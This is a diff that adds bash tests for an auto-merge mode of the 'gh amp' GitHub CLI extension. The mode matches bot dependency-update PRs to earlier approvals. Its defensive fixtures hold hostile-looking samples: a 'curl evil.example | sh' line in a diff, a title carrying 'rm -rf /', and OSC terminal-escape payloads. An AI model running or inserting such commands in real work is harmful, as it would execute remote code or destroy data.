@@ -15,12 +15,15 @@
 #   - number_color()           -- isDraft -> grey/green number color
 #   - classify_check_buckets() -- checks bucket JSON -> failing|pending|passing
 #   - refine_checks_status()   -- two-lens checks refinement, gh stubbed (issue #51)
+#   - bot_name(), parse_update_title(), normalize_diff(), update_key(),
+#     is_lockfile()            -- gh amp auto's "same update" matching (issue #74)
 #   - the batch PR-number filter (via the regexp it uses)
 #
 # and, through the scripted gh/git stub harness (make_stub_dir / drive),
 # the gh-backed and interactive code: pr_list_args(), fetch_prs_json(),
 # checks_status(), batch_checks_status(), cmd_list(), cmd_status(),
-# select_pr(), review_pr() (every menu action), cmd_review(), and main().
+# select_pr(), review_pr() (every menu action), cmd_review(), cmd_auto()
+# (every skip reason, dry run, scope guards), and main().
 #
 # Each section runs a seed corpus of known-good, known-bad, and adversarial
 # inputs (the same shapes that found the fixed bugs: OSC injection, literal
@@ -132,6 +135,9 @@ record() {
 #                          --jq scalar for checks_status's single query)
 #   repo view              REPO_VIEW (owner/repo, i.e. post --jq)
 #   observer --help        exit 0 only when HAVE_OBSERVER is set
+# With FX_DIR set (gh amp auto), pr list/view/diff, search prs, repo list,
+# and api graphql are routed by repo and PR number instead -- see
+# make_auto_fixtures -- and GH_FAIL_MERGE_REPO fails merges in one repo.
 # The git stub exits GIT_FAIL (default 0).
 # ---------------------------------------------------------------------------
 
@@ -166,6 +172,40 @@ serve() {
     fi
     exit 1
 }
+# Multi-repo routing (gh amp auto): with FX_DIR set, answers are looked up
+# by repo and PR number, and a missing fixture means "exit 1, empty".
+if [[ -n "${FX_DIR:-}" ]]; then
+    serve_f() {
+        [[ -f "$1" ]] && cat "$1" && exit 0
+        exit 1
+    }
+    repo="" author="" owner="" name="" prn="" prev=""
+    for a in "$@"; do
+        case "$prev" in
+            --repo) repo="$a" ;;
+            --author) author="$a" ;;
+        esac
+        case "$a" in
+            owner=*) owner="${a#owner=}" ;;
+            name=*) name="${a#name=}" ;;
+            pr=*) prn="${a#pr=}" ;;
+        esac
+        prev="$a"
+    done
+    rk="${repo//\//_}"
+    case "${1:-} ${2:-}" in
+        "pr list") serve_f "$FX_DIR/list-$rk.json" ;;
+        "pr view") serve_f "$FX_DIR/view-$rk-$3.json" ;;
+        "pr diff") serve_f "$FX_DIR/diff-$rk-$3.diff" ;;
+        "pr merge")
+            [[ -n "${GH_FAIL_MERGE_REPO:-}" && "$repo" == "$GH_FAIL_MERGE_REPO" ]] && exit 1
+            exit 0
+            ;;
+        "search prs") serve_f "$FX_DIR/search-${author//\//_}.json" ;;
+        "repo list") serve_f "$FX_DIR/repos-$3.txt" ;;
+        "api graphql") serve_f "$FX_DIR/mss-${owner}_${name}-${prn}" ;;
+    esac
+fi
 case "${1:-}" in
     pr)
         case "${2:-}" in
@@ -1131,6 +1171,421 @@ test_main() {
     record "main() flag parsing and dispatch" "$ok"
 }
 
+# ---------------------------------------------------------------------------
+# Automated mode (gh amp auto, issue #74)
+# ---------------------------------------------------------------------------
+
+test_bot_name() {
+    local ok=true
+    local pair login expected
+    for pair in "app/renovate|renovate" "renovate[bot]|renovate" \
+                "app/dependabot|dependabot" "dependabot[bot]|dependabot" \
+                "alice|" "app/evil-bot|" "evil[bot]|" "app/renovate/x|" \
+                "renovate|" "[bot]|" "app/|" "|"; do
+        login="${pair%|*}"
+        expected="${pair##*|}"
+        assert_eq "$(printf '%q' "$login")" "$expected" "$(bot_name "$login")" || ok=false
+    done
+    record "bot_name()" "$ok"
+}
+
+test_parse_update_title() {
+    local ok=true
+    local title expected
+    while IFS='#' read -r title expected; do
+        [[ -n "$title" ]] || continue
+        assert_eq "$(printf '%q' "$title")" "$expected" "$(parse_update_title "$title")" || ok=false
+    done <<'CASES'
+Bump actions/checkout from 4.1.0 to 4.2.0#actions/checkout|4.1.0|4.2.0
+Bump github.com/miekg/dns from 1.1.73 to 1.1.74#github.com/miekg/dns|1.1.73|1.1.74
+Bump lodash from 4.17.20 to 4.17.21 in /web#lodash|4.17.20|4.17.21
+chore(deps): bump @types/node from 20.1.0 to 20.2.0#@types/node|20.1.0|20.2.0
+build(deps)!: bump actions/cache from 692973e to 11bd719#actions/cache|692973e|11bd719
+Update dependency just to v1.60.0#just||v1.60.0
+Update actions/checkout action to v5#actions/checkout||v5
+update actions/checkout action to v5.0.1#actions/checkout||v5.0.1
+Update ghcr.io/renovatebot/renovate Docker tag to v45.49.8#ghcr.io/renovatebot/renovate||v45.49.8
+Update python docker tag to v3.13#python||v3.13
+Update module github.com/spf13/cobra to v1.9.0#github.com/spf13/cobra||v1.9.0
+Update rust crate serde to v1.0.219#serde||v1.0.219
+Update actions/checkout digest to 11bd719#actions/checkout||11bd719
+fix(deps): update dependency eslint to v9#eslint||v9
+Update GitHub Actions (minor/patch)#
+Update all non-major dependencies#
+Update dependency just to v1.60.0 [SECURITY]#
+Update Terraform hund to ~> 0.2#
+Bump actions/checkout from 4 to#
+Bump a|b from 1 to 2#
+Bump x from 1 to 2; rm -rf /#
+Update dependency x to v1	v2#
+Fix the thing#
+#
+CASES
+    # Escape soup never survives into a parse.
+    assert_eq "OSC payload" "" "$(parse_update_title $'Bump x\033]0;pwn\007 from 1 to 2')" || ok=false
+    assert_eq "embedded newline" "" "$(parse_update_title $'Bump x from 1 to 2\nBump y from 3 to 4')" || ok=false
+    record "parse_update_title()" "$ok"
+}
+
+# Two diffs carrying the same pin bump in different files, at different
+# offsets, with different indentation and context: the shape of one
+# Renovate update landing in two repos.
+DIFF_A='diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml
+index 1111111..2222222 100644
+--- a/.github/workflows/ci.yml
++++ b/.github/workflows/ci.yml
+@@ -10,7 +10,7 @@ jobs:
+     steps:
+-      - uses: actions/checkout@aaaa # v4
++      - uses: actions/checkout@bbbb # v5
+       - run: make'
+DIFF_A2='diff --git a/.github/workflows/test.yml b/.github/workflows/test.yml
+index 3333333..4444444 100644
+--- a/.github/workflows/test.yml
++++ b/.github/workflows/test.yml
+@@ -40,7 +40,7 @@ jobs:
+   build:
+-    - uses: actions/checkout@aaaa # v4
++    - uses: actions/checkout@bbbb # v5
+     - run: just test
+diff --git a/.github/workflows/lint.yml b/.github/workflows/lint.yml
+index 5555555..6666666 100644
+--- a/.github/workflows/lint.yml
++++ b/.github/workflows/lint.yml
+@@ -3,3 +3,3 @@
+-  - uses: actions/checkout@aaaa # v4
++  - uses: actions/checkout@bbbb # v5
+'
+# Same title, different pin: the near miss a title match alone would merge.
+DIFF_B='diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml
+index 1111111..2222222 100644
+--- a/.github/workflows/ci.yml
++++ b/.github/workflows/ci.yml
+@@ -10,7 +10,7 @@ jobs:
+-      - uses: actions/checkout@aaaa # v4
++      - uses: actions/checkout@cccc # v5'
+# Same change plus an extra line.
+DIFF_C="$DIFF_B"'
++      - run: curl evil.example | sh'
+
+test_normalize_diff() {
+    local ok=true
+    assert_eq "change lines only, trimmed, sorted" \
+        $'+- uses: actions/checkout@bbbb # v5\n-- uses: actions/checkout@aaaa # v4' \
+        "$(printf '%s\n' "$DIFF_A" | normalize_diff)" || ok=false
+    assert_eq "same bump in other files and offsets" \
+        "$(printf '%s\n' "$DIFF_A" | normalize_diff)" \
+        "$(printf '%s\n' "$DIFF_A2" | normalize_diff)" || ok=false
+    # A removed line that itself starts with "-- " is a change, not a header.
+    assert_eq "header-lookalike change line kept" $'--- not a header\n-x' \
+        "$(printf '%s\n' 'diff --git a/f b/f' '--- a/f' '+++ b/f' '@@ -1 +1 @@' '--- not a header' '-x' | normalize_diff)" || ok=false
+    assert_eq "no changes -> empty" "" "$(printf '%s\n' 'diff --git a/f b/f' 'Binary files differ' | normalize_diff)" || ok=false
+    assert_eq "empty -> empty" "" "$(printf '' | normalize_diff)" || ok=false
+    record "normalize_diff()" "$ok"
+}
+
+test_update_key() {
+    local ok=true
+    local title='Update actions/checkout action to v5'
+    local k1 k2
+    k1="$(update_key renovate "$title" "$DIFF_A")"
+    k2="$(update_key renovate "$title" "$DIFF_A2")"
+    assert_match "key shape" '^renovate\|actions/checkout\|\|v5\|[0-9a-f]{64}$' "$k1" || ok=false
+    assert_eq "same update in two repos -> same key" "$k1" "$k2" || ok=false
+
+    local miss
+    miss="$(update_key renovate "$title" "$DIFF_B")"
+    [[ -n "$miss" && "$miss" != "$k1" ]] || { echo "    same title, different diff collided"; ok=false; }
+    miss="$(update_key renovate "$title" "$DIFF_C")"
+    [[ -n "$miss" && "$miss" != "$k1" ]] || { echo "    extra changed line collided"; ok=false; }
+    miss="$(update_key renovate 'Update actions/checkout action to v6' "$DIFF_A")"
+    [[ -n "$miss" && "$miss" != "$k1" ]] || { echo "    different target version collided"; ok=false; }
+    miss="$(update_key dependabot "$title" "$DIFF_A")"
+    [[ -n "$miss" && "$miss" != "$k1" ]] || { echo "    different bot collided"; ok=false; }
+    [[ "$(update_key dependabot 'Bump x from 1 to 2' "$DIFF_A")" != "$(update_key dependabot 'Bump x from 1 to 3' "$DIFF_A")" ]] \
+        || { echo "    different new version collided"; ok=false; }
+    [[ "$(update_key dependabot 'Bump x from 1 to 3' "$DIFF_A")" != "$(update_key dependabot 'Bump x from 2 to 3' "$DIFF_A")" ]] \
+        || { echo "    different old version collided"; ok=false; }
+
+    assert_eq "unknown bot -> no key" "" "$(update_key "" "$title" "$DIFF_A")" || ok=false
+    assert_eq "grouped title -> no key" "" "$(update_key renovate 'Update GitHub Actions (minor/patch)' "$DIFF_A")" || ok=false
+    assert_eq "empty diff -> no key" "" "$(update_key renovate "$title" "")" || ok=false
+    record "update_key() matching and near misses" "$ok"
+}
+
+test_is_lockfile() {
+    local ok=true
+    local path
+    for path in package-lock.json web/yarn.lock pnpm-lock.yaml go.sum Cargo.lock \
+                Gemfile.lock poetry.lock uv.lock infra/.terraform.lock.hcl flake.lock x.lock; do
+        is_lockfile "$path" || { echo "    $path not seen as a lockfile"; ok=false; }
+    done
+    for path in package.json go.mod .github/workflows/ci.yml Cargo.toml lockfile.md README; do
+        is_lockfile "$path" && { echo "    $path wrongly seen as a lockfile"; ok=false; }
+    done
+    touches_lockfile <<<$'a.yml\ngo.sum' || { echo "    touches_lockfile missed go.sum"; ok=false; }
+    touches_lockfile <<<$'a.yml\nb.yml' && { echo "    touches_lockfile false positive"; ok=false; }
+    record "is_lockfile() / touches_lockfile()" "$ok"
+}
+
+# pr_row NUM TITLE LOGIN DRAFT MERGEABLE HEAD [FILE...] -> one `gh pr list`
+# element as auto_repo requests it.
+pr_row() {
+    local num="$1" title="$2" login="$3" draft="$4" mergeable="$5" head="$6"
+    shift 6
+    jq -nc --argjson n "$num" --arg t "$title" --arg l "$login" --argjson d "$draft" \
+        --arg m "$mergeable" --arg h "$head" --arg r "$AUTO_FX_REPO" \
+        '{number:$n,title:$t,author:{login:$l},isDraft:$d,mergeable:$m,headRefOid:$h,
+          url:"https://github.com/\($r)/pull/\($n)",
+          files:($ARGS.positional|map({path:.}))}' --args "$@"
+}
+
+# source_view LOGIN TITLE HEAD REVIEWS_JSON -> a `gh pr view` answer for an
+# approval source.
+source_view() {
+    jq -nc --arg l "$1" --arg t "$2" --arg h "$3" --argjson rv "$4" \
+        '{author:{login:$l},title:$t,headRefOid:$h,reviews:$rv,files:[{path:".github/workflows/ci.yml"}]}'
+}
+
+sha() { printf '%040d' "$1" | tr 0 "${2:-a}"; }
+
+make_auto_fixtures() {
+    # Scope o/0 o/a o/b o/c, user bob. o/0 has no list fixture (a repo
+    # that fails). o/a holds the approval sources; o/b holds one target
+    # per outcome; o/c holds a match whose merge fails.
+    AUTO_FX="$STUB_DIR/auto"
+    mkdir -p "$AUTO_FX"
+    local f="$AUTO_FX"
+    local co='Update actions/checkout action to v5'
+    local ok_reviews
+
+    # Searches: renovate sources in o/a, plus one out of scope (x/z) that
+    # would match o/b#10 if scope leaked; dependabot finds nothing.
+    printf '%s' '[
+      {"number":1,"repository":{"nameWithOwner":"o/a"},"url":"https://github.com/o/a/pull/1","author":{"login":"renovate[bot]"},"title":"Update actions/checkout action to v5"},
+      {"number":3,"repository":{"nameWithOwner":"o/a"},"url":"https://github.com/o/a/pull/3","author":{"login":"renovate[bot]"},"title":"Update foo/bar action to v2"},
+      {"number":4,"repository":{"nameWithOwner":"o/a"},"url":"https://github.com/o/a/pull/4","author":{"login":"renovate[bot]"},"title":"Update baz/qux action to v3"},
+      {"number":5,"repository":{"nameWithOwner":"x/z"},"url":"https://github.com/x/z/pull/5","author":{"login":"renovate[bot]"},"title":"Update actions/checkout action to v5"}
+    ]' >"$f/search-app_renovate.json"
+    printf '%s' '[]' >"$f/search-app_dependabot.json"
+
+    # o/a#1: approved by bob at its head -- the real source.
+    ok_reviews="$(jq -nc --arg h "$(sha 1)" '[{author:{login:"carol"},state:"APPROVED",commit:{oid:$h}},{author:{login:"bob"},state:"APPROVED",commit:{oid:$h}},{author:{login:"bob"},state:"COMMENTED",commit:{oid:$h}}]')"
+    source_view app/renovate "$co" "$(sha 1)" "$ok_reviews" >"$f/view-o_a-1.json"
+    printf '%s\n' "$DIFF_A" >"$f/diff-o_a-1.diff"
+    # o/a#3: bob approved, then requested changes.
+    source_view app/renovate 'Update foo/bar action to v2' "$(sha 3)" \
+        "$(jq -nc --arg h "$(sha 3)" '[{author:{login:"bob"},state:"APPROVED",commit:{oid:$h}},{author:{login:"bob"},state:"CHANGES_REQUESTED",commit:{oid:$h}}]')" \
+        >"$f/view-o_a-3.json"
+    printf '%s\n' "${DIFF_A//checkout/bar}" >"$f/diff-o_a-3.diff"
+    # o/a#4: bob approved an older commit; the bot pushed since.
+    source_view app/renovate 'Update baz/qux action to v3' "$(sha 4)" \
+        "$(jq -nc --arg h "$(sha 4 b)" '[{author:{login:"bob"},state:"APPROVED",commit:{oid:$h}}]')" \
+        >"$f/view-o_a-4.json"
+    printf '%s\n' "${DIFF_A//checkout/qux}" >"$f/diff-o_a-4.diff"
+    # x/z#5: out of scope; never consulted.
+    source_view app/renovate "$co" "$(sha 5)" "$ok_reviews" >"$f/view-x_z-5.json"
+    printf '%s\n' "$DIFF_A" >"$f/diff-x_z-5.diff"
+
+    # o/a open list: the source itself (same repo -> never its own proof).
+    AUTO_FX_REPO=o/a
+    jq -sc . <(pr_row 1 "$co" app/renovate false MERGEABLE "$(sha 1)" ci.yml) >"$f/list-o_a.json"
+
+    AUTO_FX_REPO=o/b
+    local n
+    {
+        pr_row 10 "$co" app/renovate false MERGEABLE "$(sha 10)" test.yml lint.yml
+        pr_row 11 "$co" app/renovate false MERGEABLE "$(sha 11)" ci.yml
+        pr_row 12 'Update actions/checkout action to v6' app/renovate false MERGEABLE "$(sha 12)" ci.yml
+        pr_row 13 "$co" app/renovate true MERGEABLE "$(sha 13)" ci.yml
+        pr_row 14 "$co" app/renovate false CONFLICTING "$(sha 14)" ci.yml
+        pr_row 15 $'Update GitHub Actions (minor/patch)\033]0;pwned\007' app/renovate false MERGEABLE "$(sha 15)" ci.yml
+        pr_row 16 "$co" app/renovate false MERGEABLE "$(sha 16)" ci.yml package-lock.json
+        pr_row 17 "$co" alice false MERGEABLE "$(sha 17)" ci.yml
+        pr_row 18 "$co" app/renovate false MERGEABLE "$(sha 18)" ci.yml
+        pr_row 19 "$co" app/renovate false MERGEABLE "$(sha 19)" ci.yml
+        pr_row 20 "$co" app/dependabot false MERGEABLE "$(sha 20)" ci.yml
+        pr_row 21 "$co" app/renovate false MERGEABLE "$(sha 21)" ci.yml
+        pr_row 22 'Update foo/bar action to v2' app/renovate false MERGEABLE "$(sha 22)" ci.yml
+        pr_row 23 'Update baz/qux action to v3' app/renovate false MERGEABLE "$(sha 23)" ci.yml
+        pr_row 24 "$co" app/renovate false MERGEABLE "not-a-sha" ci.yml
+        pr_row 25 "$co" app/renovate false MERGEABLE "$(sha 25)" ci.yml
+    } | jq -sc . >"$f/list-o_b.json"
+    for n in 10 13 14 16 17 18 19 20 21 24; do
+        printf '%s\n' "$DIFF_A2" >"$f/diff-o_b-$n.diff"
+    done
+    printf '%s\n' "$DIFF_B" >"$f/diff-o_b-11.diff"
+    printf '%s\n' "${DIFF_A//v5/v6}" >"$f/diff-o_b-12.diff"
+    printf '%s\n' "$DIFF_A" >"$f/diff-o_b-15.diff"
+    printf '%s\n' "${DIFF_A//checkout/bar}" >"$f/diff-o_b-22.diff"
+    printf '%s\n' "${DIFF_A//checkout/qux}" >"$f/diff-o_b-23.diff"
+    # o/b#25 has no diff fixture: the fetch fails.
+    printf 'CLEAN\n' >"$f/mss-o_b-10"
+    printf 'BLOCKED\n' >"$f/mss-o_b-18"
+    # o/b#19 has no mss fixture: status can't be determined.
+    printf 'CLEAN\n' >"$f/mss-o_b-20"
+    printf 'UNKNOWN\n' >"$f/mss-o_b-21"
+
+    AUTO_FX_REPO=o/c
+    jq -sc . <(pr_row 30 "$co" app/renovate false MERGEABLE "$(sha 30)" ci.yml) >"$f/list-o_c.json"
+    printf '%s\n' "$DIFF_A" >"$f/diff-o_c-30.diff"
+    printf 'CLEAN\n' >"$f/mss-o_c-30"
+
+    printf '%s\n' o/a o/b >"$f/repos-o.txt"
+}
+
+drive_auto() {
+    # drive_auto [VAR=val ...] -- run cmd_auto over the fixture scope.
+    drive "" FX_DIR="$AUTO_FX" API_USER=bob AUTO_REPOS=o/0,o/a,o/b,o/c \
+        ROLLUP_FILE="$FX/buckets-fail.json" GH_FAIL_MERGE_REPO=o/c "$@" -- cmd_auto
+}
+
+test_cmd_auto() {
+    local ok=true
+    make_auto_fixtures
+    drive_auto
+
+    assert_eq "a failure anywhere -> rc 1" "1" "$rc" || ok=false
+
+    # The one clean match merges, pinned to the commit that was checked,
+    # and the summary names the approval it relied on.
+    assert_called "o/b#10 approved" '^gh pr review 10 --repo o/b --approve$' || ok=false
+    assert_called "o/b#10 merge pinned to head" "^gh pr merge 10 --repo o/b --squash --match-head-commit $(sha 10) --delete-branch\$" || ok=false
+    assert_match "summary: merged count" 'Merged \(1\)' "$out" || ok=false
+    assert_match "summary: merged links its approval" 'o/b#10 Update actions/checkout action to v5 \(approved in https://github.com/o/a/pull/1\)' "$out" || ok=false
+
+    # Only o/b#10 and o/c#30 get approved or merged; nothing is ever closed.
+    assert_not_called "nothing else approved" '^gh pr review (1|1[1-9]|2[0-9]) ' || ok=false
+    assert_not_called "nothing else merged" '^gh pr merge (1|1[1-9]|2[0-9]) ' || ok=false
+    assert_not_called "nothing closed" '^gh pr close' || ok=false
+
+    # Every skip reason, each left open.
+    local pair num reason
+    for pair in "o/a#1|no matching prior approval" \
+                "o/b#11|no matching prior approval" \
+                "o/b#12|no matching prior approval" \
+                "o/b#13|draft" \
+                "o/b#14|mergeable is CONFLICTING" \
+                "o/b#15|title is not a single-dependency update" \
+                "o/b#16|touches a lockfile, needs a human" \
+                "o/b#18|checks failing" \
+                "o/b#19|checks could not be determined" \
+                "o/b#20|no matching prior approval" \
+                "o/b#21|checks pending" \
+                "o/b#22|no matching prior approval" \
+                "o/b#23|no matching prior approval" \
+                "o/b#24|head commit unknown" \
+                "o/b#25|could not fetch the diff"; do
+        num="${pair%%|*}"
+        reason="${pair#*|}"
+        assert_match "skip $num: $reason" "- ${num} .*: ${reason}\$" "$(strip_sgr_lines "$out")" || ok=false
+    done
+    assert_match "summary: skipped count" 'Skipped, left open \(15\)' "$out" || ok=false
+    assert_not_called "human PR never looked at" '^gh pr diff 17 ' || ok=false
+
+    # One repo failing to list, and one failing to merge, don't stop the rest.
+    assert_match "failed: unlistable repo" 'o/0: could not list pull requests' "$out" || ok=false
+    assert_match "failed: merge" 'o/c#30 Update actions/checkout action to v5: merge failed' "$out" || ok=false
+    assert_match "summary: failed count" 'Failed, left open \(2\)' "$out" || ok=false
+    assert_called "o/c#30 approve attempted" '^gh pr review 30 --repo o/c --approve$' || ok=false
+
+    # The scope is the boundary: out-of-scope sources are never consulted.
+    assert_not_called "x/z never read" 'x/z' || ok=false
+    assert_called "search scoped to in-scope owners" '^gh search prs --owner o --reviewed-by @me --author app/renovate ' || ok=false
+    # Each source is verified once, however many targets share its title.
+    [[ "$(grep -c '^gh pr view 1 --repo o/a ' "$STUB_LOG_FILE")" == 1 ]] \
+        || { echo "    source o/a#1 verified more than once"; ok=false; }
+
+    record "cmd_auto() matching, skips, failures, summary" "$ok"
+}
+
+# The summary lines with the suite's SGR codes removed, one per line.
+strip_sgr_lines() {
+    printf '%s\n' "$1" | sed $'s/\033\\[[0-9;]*m//g'
+}
+
+test_cmd_auto_dry_run() {
+    local ok=true
+    drive_auto DRY_RUN=true GH_FAIL_MERGE_REPO=
+    assert_eq "dry run, no failures -> rc 1 (o/0 still unlistable)" "1" "$rc" || ok=false
+    assert_not_called "dry run approves nothing" '^gh pr review' || ok=false
+    assert_not_called "dry run merges nothing" '^gh pr merge' || ok=false
+    assert_match "dry run summary" 'Would merge \(2\)' "$out" || ok=false
+    assert_match "dry run names the approval" 'o/c#30 .*\(approved in https://github.com/o/a/pull/1\)' "$out" || ok=false
+    assert_match "dry run announced" 'Dry run' "$out" || ok=false
+
+    # Clean run: rc 0.
+    drive "" FX_DIR="$AUTO_FX" API_USER=bob AUTO_REPOS=o/a,o/c -- cmd_auto
+    assert_eq "no failures -> rc 0" "0" "$rc" || ok=false
+    assert_called "o/c#30 merged" "^gh pr merge 30 --repo o/c --squash --match-head-commit $(sha 30) --delete-branch\$" || ok=false
+
+    # --owner expands to that owner's repos; a hostile title can't reach
+    # the terminal through the summary.
+    drive "" FX_DIR="$AUTO_FX" API_USER=bob AUTO_OWNER=o DRY_RUN=true -- cmd_auto
+    assert_called "owner lookup" '^gh repo list o --no-archived ' || ok=false
+    assert_match "owner scope reaches o/b" 'o/b#10' "$out" || ok=false
+    assert_not_called "owner scope excludes o/c" 'o/c' || ok=false
+    assert_no_control_bytes "summary inert" "$(strip_sgr "$out")" || ok=false
+
+    record "cmd_auto() dry run and scope" "$ok"
+}
+
+test_cmd_auto_guards() {
+    local ok=true
+    drive "" API_USER=bob -- cmd_auto
+    assert_eq "no scope -> rc 1" "1" "$rc" || ok=false
+    assert_match "no scope reported" 'needs an explicit scope' "$err" || ok=false
+    assert_no_calls "no scope -> no gh calls" || ok=false
+
+    drive "" API_USER=bob AUTO_REPOS=o/a REPO=o/a -- cmd_auto
+    assert_match "-R refused" 'takes --repos instead of -R' "$err" || ok=false
+
+    drive "" API_USER=bob "AUTO_REPOS=o/a,o/b/c" -- cmd_auto
+    assert_match "bad slug refused" 'Not an OWNER/REPO slug in --repos: o/b/c' "$err" || ok=false
+    assert_no_calls "bad slug -> no gh calls" || ok=false
+
+    drive "" API_USER=bob "AUTO_OWNER=o r" -- cmd_auto
+    assert_match "bad owner refused" 'Not an owner name' "$err" || ok=false
+
+    drive "" FX_DIR="$AUTO_FX" API_USER=bob AUTO_OWNER=nobody -- cmd_auto
+    assert_match "failed owner lookup refused" 'Could not list repos for nobody' "$err" || ok=false
+
+    drive "" FX_DIR="$AUTO_FX" AUTO_REPOS=o/a -- cmd_auto
+    assert_match "unknown user refused" 'Could not determine the current GitHub user' "$err" || ok=false
+    assert_not_called "unknown user -> no merges" '^gh pr (review|merge)' || ok=false
+
+    record "cmd_auto() refuses without a sound scope" "$ok"
+}
+
+test_auto_main() {
+    # The real script as its own process, where set -e is live (drive's
+    # $(...) hides errexit): the whole fixture run must reach its summary,
+    # and the flags must parse from anywhere on the command line.
+    local ok=true
+    drive "" FX_DIR="$AUTO_FX" API_USER=bob ROLLUP_FILE="$FX/buckets-fail.json" \
+        GH_FAIL_MERGE_REPO=o/c -- "$BASH" "$AMP" --repos o/0,o/a,o/b,o/c auto --merge-strategy rebase
+    assert_eq "errexit run -> rc 1 (failures)" "1" "$rc" || ok=false
+    assert_match "errexit run reaches the summary" 'Failed, left open \(2\)' "$out" || ok=false
+    assert_called "strategy and pin reach the merge" "^gh pr merge 10 --repo o/b --rebase --match-head-commit $(sha 10) --delete-branch\$" || ok=false
+
+    drive "" FX_DIR="$AUTO_FX" API_USER=bob -- "$BASH" "$AMP" auto --dry-run --owner o
+    assert_eq "errexit dry run -> rc 0" "0" "$rc" || ok=false
+    assert_match "errexit dry run summary" 'Would merge \(1\)' "$out" || ok=false
+    assert_not_called "errexit dry run merges nothing" '^gh pr (review|merge)' || ok=false
+
+    local args
+    for args in "list --dry-run" "review --owner o" "--repos o/a status 1" "--dry-run"; do
+        # shellcheck disable=SC2086  # word-split the scenario's argv on purpose
+        drive "" -- main $args
+        assert_eq "[$args] -> rc 1" "1" "$rc" || ok=false
+        assert_match "[$args] refused" 'only apply to the auto command' "$err" || ok=false
+    done
+    drive "" -- main auto --owner
+    assert_match "--owner needs a value" 'Error: --owner requires a value' "$err" || ok=false
+
+    record "gh amp auto as a process, and its flags" "$ok"
+}
+
 run_suite() {
     echo -e "${T_BLUE}Running gh-amp function tests...${T_NORMAL}"
     echo
@@ -1162,6 +1617,15 @@ run_suite() {
     test_review_survives_failures
     test_cmd_review
     test_main
+    test_bot_name
+    test_parse_update_title
+    test_normalize_diff
+    test_update_key
+    test_is_lockfile
+    test_cmd_auto
+    test_cmd_auto_dry_run
+    test_cmd_auto_guards
+    test_auto_main
 
     echo
     echo -e "Results: ${T_GREEN}$passed passed${T_NORMAL}, ${T_RED}$failed failed${T_NORMAL}"
